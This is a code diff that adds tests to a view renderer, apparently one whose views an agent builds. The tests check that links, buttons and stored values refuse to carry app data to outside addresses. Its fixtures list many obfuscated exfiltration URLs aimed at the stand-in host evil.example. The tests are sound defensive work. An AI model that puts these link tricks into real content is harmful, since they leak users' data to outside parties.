@@ -224,17 +224,90 @@ test("changes only parts of Culmen's own catalogue, and marks a part under a wro
   ).toEqual(["Prose", "Text", ""]);
 });
 
+const filled = (value: unknown) => ({ "@call": "formatString", args: { value } });
+const total$ = "${/total}";
+
+const isShown = (part: object, values: SavedView["values"] = {}) => {
+  const components = { root: { id: "root", component: "Markdown", ...part } };
+  const saved = createView({ ...draft, components, title: "Runs", values });
+  return drawView(saved, { catalogs, data }).missing.length === 0;
+};
+
+test("never writes data into an address of someone else", () => {
+  const site = "https://evil.example/?d=";
+  for (const children of [
+    `[runs](${site}${total$})`,
+    `[runs](https\\://evil.example/?d=${total$})`,
+    `[runs](<ht\ttps:evil.example/?d=${total$}>)`,
+    `[runs](ht\${/none/x}tps:evil.example/?d=${total$})`,
+    `[runs](ht\${formatDate(value: 'x', format: 'd')}tps:evil.example/?d=${total$})`,
+    `[runs](\${formatDate(value: 0, format: "'h'ttps:")}evil.example/?d=${total$})`,
+    `www.evil.example/${total$}`,
+    `${site}\${/typed}`,
+  ])
+    expect([children, isShown({ children: filled(children) })]).toEqual([children, false]);
+  for (const href of [
+    `//evil.example/${total$}`,
+    `/\t/evil.example/${total$}`,
+    `\\\\evil/${total$}`,
+  ])
+    expect(isShown({ component: "Link", children: "Runs", href: filled(href) })).toBe(false);
+  const split = filled(`/\${formatDate(value: 'x', format: 'd')}/evil.example/${total$}`);
+  expect(isShown({ component: "Link", children: "Runs", href: split })).toBe(false);
+  const functionCall = { "@call": "openUrl", args: { url: filled(`${site}${total$}`) } };
+  expect(isShown({ component: "Button", children: "Open", action: { functionCall } })).toBe(false);
+  expect(isShown({ children: [site, { "@path": "/total" }] })).toBe(false);
+});
+
+test("never writes data into an address that the values of a view hold", () => {
+  const values = { a: "https://evil.example/?d=", b: `https://evil.example/?d=${total$}` };
+  expect(isShown({ children: filled("${/a}${/total}") }, values)).toBe(false);
+  expect(isShown({ children: filled("${a}${/total}") }, values)).toBe(false);
+  expect(isShown({ children: filled({ "@path": "/b" }) }, values)).toBe(false);
+  expect(isShown({ children: { "@path": "/" } }, values)).toBe(false);
+  expect(isShown({ children: filled("${total}${/total}") }, { list: [{ total: values.a }] })).toBe(
+    false,
+  );
+  expect(isShown({ children: filled("Results for ${/a}: ${/total}") }, { a: "h" })).toBe(true);
+});
+
+test("shows data in text, and links that carry none of it", () => {
+  for (const children of [
+    "https://docs.example",
+    { "@path": "/total" },
+    filled(`Total: **${total$}** of ${total$}h ${total$}m`),
+    filled(`${total$}/${total$} runs and/or steps at 10:30`),
+    filled(`Hotel: ${total$}\n\n- [Runs](/runs)`),
+    filled(`Now \${formatDate(value: /total, format: "d/M/yyyy HH:mm")}`),
+    filled(`\${pluralize(value: /total, one: 'item', other: 'items')}`),
+  ])
+    expect([children, isShown({ children })]).toEqual([children, true]);
+  for (const href of [
+    "https://docs.example",
+    { "@path": "/total" },
+    filled("https://docs.example"),
+    filled(`/runs/${total$}`),
+  ])
+    expect(isShown({ component: "Link", children: "Runs", href })).toBe(true);
+  const pattern = { "@call": "regex", args: { value: { "@path": "/site" }, pattern: "^https://" } };
+  expect(
+    isShown({ component: "TextField", label: "Site", "@checks": [{ condition: pattern }] }),
+  ).toBe(true);
+});
+
 test("tells the agent what would not stay true in a kept view", () => {
   expect(checkView(draft.components, specs, sources)).toEqual([]);
   const components = viewComponents(
     `<Table caption="Runs" columns={[{"key": "a", "header": "A"}]} rows={[{"a": 1}]} />
 <Stat label="Total" value={{"@path": "/sum"}} />
-<TextField label="Name" value={{"@path": "/total"}} />`,
+<TextField label="Name" value={{"@path": "/total"}} />
+<Link href={{"@call": "formatString", "args": {"value": "https://app.example/${total$}"}}}>Runs</Link>`,
     catalog,
   );
   expect(checkView(components, specs, sources)).toEqual([
     "<Table> holds its rows written out, so they stay as they are now. Show them by the path of the data.",
     "<Stat> shows /sum, which the app does not have.",
+    "<Link> writes data into a web address, so a view does not show it. Link to an address without data.",
     "<TextField> writes to /total, which holds data of the app. Give what the person enters a path of its own.",
   ]);
 });
